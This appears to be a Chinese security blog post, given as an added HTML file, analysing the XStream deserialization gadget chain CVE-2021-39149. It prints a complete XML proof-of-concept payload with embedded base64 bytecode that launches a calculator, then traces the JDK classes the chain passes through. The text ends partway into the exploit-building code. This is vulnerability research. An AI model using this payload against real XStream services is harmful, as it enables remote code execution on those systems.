@@ -1,0 +1,751 @@
+
+
+<!DOCTYPE html>
+<html lang="zh-CN" data-default-color-scheme=auto>
+
+
+
+<head>
+  <meta charset="UTF-8">
+  <link rel="apple-touch-icon" sizes="76x76" href="/img/fluid.png">
+  <link rel="icon" href="/img/fluid.png">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=5.0, shrink-to-fit=no">
+  <meta http-equiv="x-ua-compatible" content="ie=edge">
+  
+  <meta name="theme-color" content="#2f4154">
+  <meta name="author" content="unam4">
+  <meta name="keywords" content="">
+  
+    <meta name="description" content="0x01 简介​	Xstream的利用链都是很值得学习的，hessian的利用链基本都是照搬Xstream，在漏洞挖掘中碰到了xstream，发现了一个非常有意思的利用链，所以就学习下，随便进行扩展。 0x02 分析CVE-2021-39149 xstream中非常值得学习的一条gadget。 1234567891011121314151617181920212223242526272829303">
+<meta property="og:type" content="article">
+<meta property="og:title" content="java动态代理触发触发命令执行">
+<meta property="og:url" content="https://unam4.github.io/2024/12/28/java%E5%8A%A8%E6%80%81%E4%BB%A3%E7%90%86%E8%A7%A6%E5%8F%91%E8%A7%A6%E5%8F%91%E5%91%BD%E4%BB%A4%E6%89%A7%E8%A1%8C/index.html">
+<meta property="og:site_name" content="unam4">
+<meta property="og:description" content="0x01 简介​	Xstream的利用链都是很值得学习的，hessian的利用链基本都是照搬Xstream，在漏洞挖掘中碰到了xstream，发现了一个非常有意思的利用链，所以就学习下，随便进行扩展。 0x02 分析CVE-2021-39149 xstream中非常值得学习的一条gadget。 1234567891011121314151617181920212223242526272829303">
+<meta property="og:locale" content="zh_CN">
+<meta property="og:image" content="https://unam4.github.io/2024/12/28/java%E5%8A%A8%E6%80%81%E4%BB%A3%E7%90%86%E8%A7%A6%E5%8F%91%E8%A7%A6%E5%8F%91%E5%91%BD%E4%BB%A4%E6%89%A7%E8%A1%8C/image-20241228034951608.png">
+<meta property="og:image" content="https://unam4.github.io/2024/12/28/java%E5%8A%A8%E6%80%81%E4%BB%A3%E7%90%86%E8%A7%A6%E5%8F%91%E8%A7%A6%E5%8F%91%E5%91%BD%E4%BB%A4%E6%89%A7%E8%A1%8C/image-20241228034516613.png">
+<meta property="og:image" content="https://unam4.github.io/2024/12/28/java%E5%8A%A8%E6%80%81%E4%BB%A3%E7%90%86%E8%A7%A6%E5%8F%91%E8%A7%A6%E5%8F%91%E5%91%BD%E4%BB%A4%E6%89%A7%E8%A1%8C/image-20241228035951146.png">
+<meta property="article:published_time" content="2024-12-27T18:47:13.000Z">
+<meta property="article:modified_time" content="2025-01-30T16:37:24.093Z">
+<meta property="article:author" content="unam4">
+<meta name="twitter:card" content="summary_large_image">
+<meta name="twitter:image" content="https://unam4.github.io/2024/12/28/java%E5%8A%A8%E6%80%81%E4%BB%A3%E7%90%86%E8%A7%A6%E5%8F%91%E8%A7%A6%E5%8F%91%E5%91%BD%E4%BB%A4%E6%89%A7%E8%A1%8C/image-20241228034951608.png">
+  
+  
+    <meta name="referrer" content="no-referrer-when-downgrade">
+  
+  
+  <title>java动态代理触发触发命令执行 - unam4</title>
+
+  <link  rel="stylesheet" href="https://lib.baomitu.com/twitter-bootstrap/4.6.1/css/bootstrap.min.css" />
+
+
+
+  <link  rel="stylesheet" href="https://lib.baomitu.com/github-markdown-css/4.0.0/github-markdown.min.css" />
+
+  <link  rel="stylesheet" href="https://lib.baomitu.com/hint.css/2.7.0/hint.min.css" />
+
+  <link  rel="stylesheet" href="https://lib.baomitu.com/fancybox/3.5.7/jquery.fancybox.min.css" />
+
+
+
+<!-- 主题依赖的图标库，不要自行修改 -->
+<!-- Do not modify the link that theme dependent icons -->
+
+<link rel="stylesheet" href="//at.alicdn.com/t/font_1749284_hj8rtnfg7um.css">
+
+
+
+<link rel="stylesheet" href="//at.alicdn.com/t/font_1736178_lbnruvf0jn.css">
+
+
+<link  rel="stylesheet" href="/css/main.css" />
+
+
+  <link id="highlight-css" rel="stylesheet" href="/css/highlight.css" />
+  
+    <link id="highlight-css-dark" rel="stylesheet" href="/css/highlight-dark.css" />
+  
+
+
+
+
+  <script id="fluid-configs">
+    var Fluid = window.Fluid || {};
+    Fluid.ctx = Object.assign({}, Fluid.ctx)
+    var CONFIG = {"hostname":"unam4.github.io","root":"/","version":"1.9.6","typing":{"enable":true,"typeSpeed":70,"cursorChar":"_","loop":false,"scope":[]},"anchorjs":{"enable":true,"element":"h1,h2,h3,h4,h5,h6","placement":"left","visible":"hover","icon":""},"progressbar":{"enable":true,"height_px":3,"color":"#29d","options":{"showSpinner":false,"trickleSpeed":100}},"code_language":{"enable":true,"default":"TEXT"},"copy_btn":true,"image_caption":{"enable":true},"image_zoom":{"enable":true,"img_url_replace":["",""]},"toc":{"enable":true,"placement":"right","headingSelector":"h1,h2,h3,h4,h5,h6","collapseDepth":0},"lazyload":{"enable":true,"loading_img":"/img/loading.gif","onlypost":false,"offset_factor":2},"web_analytics":{"enable":false,"follow_dnt":true,"baidu":null,"google":{"measurement_id":null},"tencent":{"sid":null,"cid":null},"woyaola":null,"cnzz":null,"leancloud":{"app_id":null,"app_key":null,"server_url":null,"path":"window.location.pathname","ignore_local":false}},"search_path":"/local-search.xml","include_content_in_search":true};
+
+    if (CONFIG.web_analytics.follow_dnt) {
+      var dntVal = navigator.doNotTrack || window.doNotTrack || navigator.msDoNotTrack;
+      Fluid.ctx.dnt = dntVal && (dntVal.startsWith('1') || dntVal.startsWith('yes') || dntVal.startsWith('on'));
+    }
+  </script>
+  <script  src="/js/utils.js" ></script>
+  <script  src="/js/color-schema.js" ></script>
+  
+
+
+  
+<meta name="generator" content="Hexo 7.0.0"></head>
+
+
+<body>
+  
+
+  <header>
+    
+
+<div class="header-inner" style="height: 70vh;">
+  <nav id="navbar" class="navbar fixed-top  navbar-expand-lg navbar-dark scrolling-navbar">
+  <div class="container">
+    <a class="navbar-brand" href="/">
+      <strong>unam4&#39;s Blog</strong>
+    </a>
+
+    <button id="navbar-toggler-btn" class="navbar-toggler" type="button" data-toggle="collapse"
+            data-target="#navbarSupportedContent"
+            aria-controls="navbarSupportedContent" aria-expanded="false" aria-label="Toggle navigation">
+      <div class="animated-icon"><span></span><span></span><span></span></div>
+    </button>
+
+    <!-- Collapsible content -->
+    <div class="collapse navbar-collapse" id="navbarSupportedContent">
+      <ul class="navbar-nav ml-auto text-center">
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/" target="_self">
+                <i class="iconfont icon-home-fill"></i>
+                <span>首页</span>
+              </a>
+            </li>
+          
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/archives/" target="_self">
+                <i class="iconfont icon-archive-fill"></i>
+                <span>归档</span>
+              </a>
+            </li>
+          
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/categories/" target="_self">
+                <i class="iconfont icon-category-fill"></i>
+                <span>分类</span>
+              </a>
+            </li>
+          
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/tags/" target="_self">
+                <i class="iconfont icon-tags-fill"></i>
+                <span>标签</span>
+              </a>
+            </li>
+          
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/about/" target="_self">
+                <i class="iconfont icon-user-fill"></i>
+                <span>关于</span>
+              </a>
+            </li>
+          
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/links/" target="_self">
+                <i class="iconfont icon-link-fill"></i>
+                <span>友链</span>
+              </a>
+            </li>
+          
+        
+        
+          <li class="nav-item" id="search-btn">
+            <a class="nav-link" target="_self" href="javascript:;" data-toggle="modal" data-target="#modalSearch" aria-label="Search">
+              <i class="iconfont icon-search"></i>
+            </a>
+          </li>
+          
+        
+        
+          <li class="nav-item" id="color-toggle-btn">
+            <a class="nav-link" target="_self" href="javascript:;" aria-label="Color Toggle">
+              <i class="iconfont icon-dark" id="color-toggle-icon"></i>
+            </a>
+          </li>
+        
+      </ul>
+    </div>
+  </div>
+</nav>
+
+  
+
+<div id="banner" class="banner" parallax=true
+     style="background: url('/img/01.png') no-repeat center center; background-size: cover;">
+  <div class="full-bg-img">
+    <div class="mask flex-center" style="background-color: rgba(0, 0, 0, 0.3)">
+      <div class="banner-text text-center fade-in-up">
+        <div class="h2">
+          
+            <span id="subtitle" data-typed-text="java动态代理触发触发命令执行"></span>
+          
+        </div>
+
+        
+          
+  <div class="mt-3">
+    
+    
+      <span class="post-meta">
+        <i class="iconfont icon-date-fill" aria-hidden="true"></i>
+        <time datetime="2024-12-28 02:47" pubdate>
+          2024年12月28日 凌晨
+        </time>
+      </span>
+    
+  </div>
+
+  <div class="mt-1">
+    
+      <span class="post-meta mr-2">
+        <i class="iconfont icon-chart"></i>
+        
+          825 字
+        
+      </span>
+    
+
+    
+      <span class="post-meta mr-2">
+        <i class="iconfont icon-clock-fill"></i>
+        
+        
+        
+          7 分钟
+        
+      </span>
+    
+
+    
+    
+  </div>
+
+
+        
+      </div>
+
+      
+    </div>
+  </div>
+</div>
+
+</div>
+
+  </header>
+
+  <main>
+    
+      
+
+<div class="container-fluid nopadding-x">
+  <div class="row nomargin-x">
+    <div class="side-col d-none d-lg-block col-lg-2">
+      
+
+    </div>
+
+    <div class="col-lg-8 nopadding-x-md">
+      <div class="container nopadding-x-md" id="board-ctn">
+        <div id="board">
+          <article class="post-content mx-auto">
+            <h1 id="seo-header">java动态代理触发触发命令执行</h1>
+            
+            
+              <div class="markdown-body">
+                
+                <h3 id="0x01-简介"><a href="#0x01-简介" class="headerlink" title="0x01 简介"></a>0x01 简介</h3><p>​ Xstream的利用链都是很值得学习的，hessian的利用链基本都是照搬Xstream，在漏洞挖掘中碰到了xstream，发现了一个非常有意思的利用链，所以就学习下，随便进行扩展。</p>
+<h3 id="0x02-分析"><a href="#0x02-分析" class="headerlink" title="0x02 分析"></a>0x02 分析</h3><p>CVE-2021-39149</p>
+<p>xstream中非常值得学习的一条gadget。</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br></pre></td><td class="code"><pre><code class="hljs java">&lt;map&gt;<br>  &lt;entry&gt;<br>    &lt;dynamic-proxy&gt;<br>      &lt;interface&gt;map&lt;/interface&gt;<br>      &lt;interface&gt;java.lang.Cloneable&lt;/interface&gt;<br>      &lt;interface&gt;java.io.Serializable&lt;/interface&gt;<br>      &lt;<span class="hljs-type">handler</span> <span class="hljs-variable">class</span><span class="hljs-operator">=</span><span class="hljs-string">&quot;com.sun.corba.se.spi.orbutil.proxy.CompositeInvocationHandlerImpl&quot;</span>&gt;<br>        &lt;<span class="hljs-type">classToInvocationHandler</span> <span class="hljs-variable">class</span><span class="hljs-operator">=</span><span class="hljs-string">&quot;linked-hash-map&quot;</span>/&gt;<br>        &lt;<span class="hljs-type">defaultHandler</span> <span class="hljs-variable">class</span><span class="hljs-operator">=</span><span class="hljs-string">&quot;sun.tracing.NullProvider&quot;</span>&gt;<br>          &lt;active&gt;<span class="hljs-literal">true</span>&lt;/active&gt;<br>          &lt;providerType&gt;java.lang.Object&lt;/providerType&gt;<br>          &lt;probes&gt;<br>            &lt;entry&gt;<br>              &lt;method&gt;<br>                &lt;class&gt;java.lang.Object&lt;/class&gt;<br>                &lt;name&gt;hashCode&lt;/name&gt;<br>                &lt;parameter-types/&gt;<br>              &lt;/method&gt;<br>              &lt;sun.tracing.dtrace.DTraceProbe&gt;<br>                &lt;<span class="hljs-type">proxy</span> <span class="hljs-variable">class</span><span class="hljs-operator">=</span><span class="hljs-string">&quot;com.sun.org.apache.xalan.internal.xsltc.trax.TemplatesImpl&quot;</span> serialization=<span class="hljs-string">&quot;custom&quot;</span>&gt;<br>                  &lt;com.sun.org.apache.xalan.internal.xsltc.trax.TemplatesImpl&gt;<br>                    &lt;<span class="hljs-keyword">default</span>&gt;<br>                      &lt;__name&gt;moresec197535764046369&lt;/__name&gt;<br>                      &lt;__bytecodes&gt;<br>                        &lt;<span class="hljs-type">byte</span>-array&gt;yv66vgAAADQAHAEABGNhbGMHAAEBABBqYXZhL2xhbmcvT2JqZWN0BwADAQAKU291cmNlRmlsZQEACWNhbGMuamF2YQEAQGNvbS9zdW4vb3JnL2FwYWNoZS94YWxhbi9pbnRlcm5hbC94c2x0Yy9ydW50aW1lL0Fic3RyYWN0VHJhbnNsZXQHAAcBAAg8Y2xpbml0PgEAAygpVgEABENvZGUBABFqYXZhL2xhbmcvUnVudGltZQcADAEACmdldFJ1bnRpbWUBABUoKUxqYXZhL2xhbmcvUnVudGltZTsMAA4ADwoADQAQAQASb3BlbiAtYSBjYWxjdWxhdG9yCAASAQAEZXhlYwEAJyhMamF2YS9sYW5nL1N0cmluZzspTGphdmEvbGFuZy9Qcm9jZXNzOwwAFAAVCgANABYBAA1TdGFja01hcFRhYmxlAQAGPGluaXQ+DAAZAAoKAAgAGgAhAAIACAAAAAAAAgAIAAkACgABAAsAAAAkAAMAAgAAAA+nAAMBTLgAERITtgAXV7EAAAABABgAAAADAAEDAAEAGQAKAAEACwAAABEAAQABAAAABSq3ABuxAAAAAAABAAUAAAACAAY=&lt;/<span class="hljs-type">byte</span>-array&gt;<br>                      &lt;/__bytecodes&gt;<br>                      &lt;__transletIndex&gt;-<span class="hljs-number">1</span>&lt;/__transletIndex&gt;<br>                      &lt;__indentNumber&gt;<span class="hljs-number">0</span>&lt;/__indentNumber&gt;<br>                    &lt;/<span class="hljs-keyword">default</span>&gt;<br>                    &lt;<span class="hljs-type">boolean</span>&gt;<span class="hljs-literal">false</span>&lt;/<span class="hljs-type">boolean</span>&gt;<br>                  &lt;/com.sun.org.apache.xalan.internal.xsltc.trax.TemplatesImpl&gt;<br>                &lt;/proxy&gt;<br>                &lt;implementing__method&gt;<br>                  &lt;class&gt;com.sun.org.apache.xalan.internal.xsltc.trax.TemplatesImpl&lt;/class&gt;<br>                  &lt;name&gt;getOutputProperties&lt;/name&gt;<br>                  &lt;parameter-types/&gt;<br>                &lt;/implementing__method&gt;<br>              &lt;/sun.tracing.dtrace.DTraceProbe&gt;<br>            &lt;/entry&gt;<br>          &lt;/probes&gt;<br>        &lt;/defaultHandler&gt;<br>      &lt;/handler&gt;<br>    &lt;/dynamic-proxy&gt;<br>    &lt;dynamic-<span class="hljs-type">proxy</span> <span class="hljs-variable">reference</span><span class="hljs-operator">=</span><span class="hljs-string">&quot;../dynamic-proxy&quot;</span>/&gt;<br>  &lt;/entry&gt;<br>&lt;/map&gt;<br></code></pre></td></tr></table></figure>
+
+<p>从poc就可以分析主要通过动态代理了map类，使用的handler为CompositeInvocationHandlerImpl。</p>
+<p><strong>com.sun.corba.se.spi.orbutil.proxy.CompositeInvocationHandlerImpl</strong></p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br></pre></td><td class="code"><pre><code class="hljs java"><span class="hljs-keyword">public</span> <span class="hljs-keyword">class</span> <span class="hljs-title class_">CompositeInvocationHandlerImpl</span> <span class="hljs-keyword">implements</span><br>    <span class="hljs-title class_">CompositeInvocationHandler</span><br>&#123;<br>    <span class="hljs-keyword">private</span> <span class="hljs-type">Map</span> <span class="hljs-variable">classToInvocationHandler</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">LinkedHashMap</span>() ;<br>    <span class="hljs-keyword">private</span> <span class="hljs-type">InvocationHandler</span> <span class="hljs-variable">defaultHandler</span> <span class="hljs-operator">=</span> <span class="hljs-literal">null</span> ;<br>...<br>      <span class="hljs-keyword">public</span> <span class="hljs-type">Object</span> <span class="hljs-title function_">invoke</span><span class="hljs-params">( Object proxy, Method method, Object[] args )</span><br>        <span class="hljs-keyword">throws</span> Throwable<br>    &#123;<br>        <span class="hljs-comment">// Note that the declaring class in method is the interface</span><br>        <span class="hljs-comment">// in which the method was defined, not the proxy class.</span><br>        <span class="hljs-type">Class</span> <span class="hljs-variable">cls</span> <span class="hljs-operator">=</span> method.getDeclaringClass() ;<br>        <span class="hljs-type">InvocationHandler</span> <span class="hljs-variable">handler</span> <span class="hljs-operator">=</span><br>            (InvocationHandler)classToInvocationHandler.get( cls ) ;<br><br>        <span class="hljs-keyword">if</span> (handler == <span class="hljs-literal">null</span>) &#123;<br>            <span class="hljs-keyword">if</span> (defaultHandler != <span class="hljs-literal">null</span>)<br>                handler = defaultHandler ;<br>            <span class="hljs-keyword">else</span> &#123;<br>                <span class="hljs-type">ORBUtilSystemException</span> <span class="hljs-variable">wrapper</span> <span class="hljs-operator">=</span> ORBUtilSystemException.get(<br>                    CORBALogDomains.UTIL ) ;<br>                <span class="hljs-keyword">throw</span> wrapper.noInvocationHandler( <span class="hljs-string">&quot;\&quot;&quot;</span> + method.toString() +<br>                    <span class="hljs-string">&quot;\&quot;&quot;</span> ) ;<br>            &#125;<br>        &#125;<br>        <span class="hljs-keyword">return</span> handler.invoke( proxy, method, args ) ;<br>    &#125;<br>  ....<br></code></pre></td></tr></table></figure>
+
+<p>可以看到他有两个属性defaultHandler，classToInvocationHandler。他的invoke里面，先从classToInvocationHandler里面获取handler，获取不到就用defaultHandler，最后有调用了defaultHandler的invoker。</p>
+<p><strong>这里不就是标准的二次调用动态代理么，有点意思。</strong></p>
+<p><strong>sun.tracing.NullProvider</strong></p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br></pre></td><td class="code"><pre><code class="hljs java"><span class="hljs-keyword">class</span> <span class="hljs-title class_">NullProvider</span> <span class="hljs-keyword">extends</span> <span class="hljs-title class_">ProviderSkeleton</span> &#123;<br><br>    NullProvider(Class&lt;? <span class="hljs-keyword">extends</span> <span class="hljs-title class_">Provider</span>&gt; type) &#123;<br>        <span class="hljs-built_in">super</span>(type);<br>    &#125;<br><br>    <span class="hljs-keyword">protected</span> <span class="hljs-type">ProbeSkeleton</span> <span class="hljs-title function_">createProbe</span><span class="hljs-params">(Method m)</span> &#123;<br>        <span class="hljs-keyword">return</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">NullProbe</span>(m.getParameterTypes());<br>    &#125;<br>&#125;<br></code></pre></td></tr></table></figure>
+
+<p>他没有invoker，进而调用父类sun.tracing.ProviderSkeleton的invoker方法,ProviderSkeleton他是一个抽象类。</p>
+<p><img src="/2024/12/28/java%E5%8A%A8%E6%80%81%E4%BB%A3%E7%90%86%E8%A7%A6%E5%8F%91%E8%A7%A6%E5%8F%91%E5%91%BD%E4%BB%A4%E6%89%A7%E8%A1%8C/image-20241228034951608.png" srcset="/img/loading.gif" lazyload alt="image-20241228034951608"></p>
+<p>它有四个子类，这里四个子类都没有实现invoker方法，所以这里四个只要没有active,providerType,probe 和父类一样的属性就可以拿来构造，因为本质是调用父类的invoker。查看后，其中<strong>sun.tracing.PrintStreamProvider，sun.tracing.NullProvider，sun.tracing.MultiplexProvider</strong> 可以拿来构造。</p>
+<p><strong>sun.tracing.ProviderSkeleton</strong></p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br></pre></td><td class="code"><pre><code class="hljs java"><span class="hljs-keyword">public</span> <span class="hljs-keyword">abstract</span> <span class="hljs-keyword">class</span> <span class="hljs-title class_">ProviderSkeleton</span> <span class="hljs-keyword">implements</span> <span class="hljs-title class_">InvocationHandler</span>, Provider &#123;<br><br>    <span class="hljs-keyword">protected</span> <span class="hljs-type">boolean</span> active; <span class="hljs-comment">// set to false after dispose() is called</span><br>    <span class="hljs-keyword">protected</span> Class&lt;? <span class="hljs-keyword">extends</span> <span class="hljs-title class_">Provider</span>&gt; providerType; <span class="hljs-comment">// user&#x27;s interface</span><br>    <span class="hljs-keyword">protected</span> HashMap&lt;Method, ProbeSkeleton&gt; probes; <span class="hljs-comment">// methods to probes</span><br>...<br>      <span class="hljs-keyword">public</span> <span class="hljs-type">Object</span> <span class="hljs-title function_">invoke</span><span class="hljs-params">(Object proxy, Method method, Object[] args)</span> &#123;<br>        <span class="hljs-type">Class</span> <span class="hljs-variable">declaringClass</span> <span class="hljs-operator">=</span> method.getDeclaringClass();<br>        <span class="hljs-comment">// not a provider subtype&#x27;s own method</span><br>        <span class="hljs-keyword">if</span> (declaringClass != providerType) &#123;<br>            <span class="hljs-keyword">try</span> &#123;<br>                <span class="hljs-comment">// delegate only to methods declared by</span><br>                <span class="hljs-comment">// com.sun.tracing.Provider or java.lang.Object</span><br>                <span class="hljs-keyword">if</span> (declaringClass == Provider.class ||<br>                    declaringClass == Object.class) &#123;<br>                    <span class="hljs-keyword">return</span> method.invoke(<span class="hljs-built_in">this</span>, args);<br>                &#125; <span class="hljs-keyword">else</span> &#123;<br>                    <span class="hljs-comment">// assert false : &quot;this should never happen&quot;</span><br>                    <span class="hljs-comment">//    reaching here would indicate a breach</span><br>                    <span class="hljs-comment">//    in security in the higher layers</span><br>                    <span class="hljs-keyword">throw</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">SecurityException</span>();<br>                &#125;<br>            &#125; <span class="hljs-keyword">catch</span> (IllegalAccessException e) &#123;<br>                <span class="hljs-keyword">assert</span> <span class="hljs-literal">false</span>;<br>            &#125; <span class="hljs-keyword">catch</span> (InvocationTargetException e) &#123;<br>                <span class="hljs-keyword">assert</span> <span class="hljs-literal">false</span>;<br>            &#125;<br>        &#125; <span class="hljs-keyword">else</span> &#123;<br>            triggerProbe(method, args);<br>        &#125;<br>        <span class="hljs-keyword">return</span> <span class="hljs-literal">null</span>;<br>    &#125;<br>  .....<br></code></pre></td></tr></table></figure>
+
+<p>前面判断一下代理类的是否属于（providerType）interface，不等于在判断，没什么用。我们主要就是要看另一个处理triggerProbe</p>
+<p>sun.tracing.ProviderSkeleton#triggerProbe</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br></pre></td><td class="code"><pre><code class="hljs java"><span class="hljs-keyword">protected</span> <span class="hljs-type">void</span> <span class="hljs-title function_">triggerProbe</span><span class="hljs-params">(Method method, Object[] args)</span> &#123;<br>    <span class="hljs-keyword">if</span> (active) &#123;<br>        <span class="hljs-type">ProbeSkeleton</span> <span class="hljs-variable">p</span> <span class="hljs-operator">=</span> probes.get(method);<br>        <span class="hljs-keyword">if</span> (p != <span class="hljs-literal">null</span>) &#123;<br>            <span class="hljs-comment">// Skips argument check -- already done by javac</span><br>            p.uncheckedTrigger(args);<br>        &#125;<br>    &#125;<br>&#125;<br></code></pre></td></tr></table></figure>
+
+<p>从probes获取ProbeSkeleton对象，然后调用uncheckedTrigger方法。probes，active都是feid，我们可以直接构造。</p>
+<p><strong>sun.tracing.ProbeSkeleton#uncheckedTrigger</strong></p>
+<p>他是一个abstract，一共四个实现类<img src="/2024/12/28/java%E5%8A%A8%E6%80%81%E4%BB%A3%E7%90%86%E8%A7%A6%E5%8F%91%E8%A7%A6%E5%8F%91%E5%91%BD%E4%BB%A4%E6%89%A7%E8%A1%8C/image-20241228034516613.png" srcset="/img/loading.gif" lazyload alt="image-20241228034516613"></p>
+<p>DTraceProbe可用，其余三个没有课利用的地方，</p>
+<p>sun.tracing.dtrace.DTraceProbe#uncheckedTrigger</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br></pre></td><td class="code"><pre><code class="hljs java"><span class="hljs-keyword">class</span> <span class="hljs-title class_">DTraceProbe</span> <span class="hljs-keyword">extends</span> <span class="hljs-title class_">ProbeSkeleton</span> &#123;<br>    <span class="hljs-keyword">private</span> Object proxy;<br>    <span class="hljs-keyword">private</span> Method declared_method;<br>    <span class="hljs-keyword">private</span> Method implementing_method;<br>  ...<br>        <span class="hljs-keyword">public</span> <span class="hljs-type">void</span> <span class="hljs-title function_">uncheckedTrigger</span><span class="hljs-params">(Object[] args)</span> &#123;<br>        <span class="hljs-keyword">try</span> &#123;<br>            implementing_method.invoke(proxy, args);<br>        &#125; <span class="hljs-keyword">catch</span> (IllegalAccessException e) &#123;<br>            <span class="hljs-keyword">assert</span> <span class="hljs-literal">false</span>;<br>        &#125; <span class="hljs-keyword">catch</span> (InvocationTargetException e) &#123;<br>            <span class="hljs-keyword">assert</span> <span class="hljs-literal">false</span>;<br>        &#125;<br>    &#125;<br>  ....<br></code></pre></td></tr></table></figure>
+
+<p>可以看到这里implementing_method,proxy都是fied，我们可控，args是触发代理的方法的参数值，也可控，这样就完成反射调用。</p>
+<p>通过以上分析，我们可以得出结论，<strong>classToInvocationHandler</strong>是一个二次调用动态代理，也就是我们跳过它，直接设置代理类为<strong>sun.tracing.ProviderSkeleton</strong>抽象类下面的四个实现类之一就行了，然后对feid修改，使其走到<strong>triggerProbe</strong>，在触发<strong>DTraceProbe#uncheckedTrigger</strong>完成调用。致于<strong>CompositeInvocationHandlerImpl</strong>，完全可以留着以后二次进行绕过麻。同理<strong>CompositeInvocationHandlerImpl</strong>, 他也有一个实现类<strong>CustomCompositeInvocationHandlerImpl</strong>，没有实现invoker，必要时也可用<strong>CustomCompositeInvocationHandlerImpl</strong>来触发二次次动态代理。</p>
+<p><img src="/2024/12/28/java%E5%8A%A8%E6%80%81%E4%BB%A3%E7%90%86%E8%A7%A6%E5%8F%91%E8%A7%A6%E5%8F%91%E5%91%BD%E4%BB%A4%E6%89%A7%E8%A1%8C/image-20241228035951146.png" srcset="/img/loading.gif" lazyload alt="image-20241228035951146"></p>
+<p>他们继承ser接口，说不定在某些时候可以有在jdk gadget用上。</p>
+<h3 id="0x03-构造利用链"><a href="#0x03-构造利用链" class="headerlink" title="0x03 构造利用链"></a>0x03 构造利用链</h3><h4 id="无参数（map触发）"><a href="#无参数（map触发）" class="headerlink" title="无参数（map触发）"></a>无参数（map触发）</h4><p>本质就是动态代理触发，入口第一时间就能效果到map类，map在反序列化时会进行hash计算触发hashcode，</p>
+<p>所以非常简单就能构造出来。</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br></pre></td><td class="code"><pre><code class="hljs java">        <span class="hljs-type">ClassPool</span> <span class="hljs-variable">pool</span> 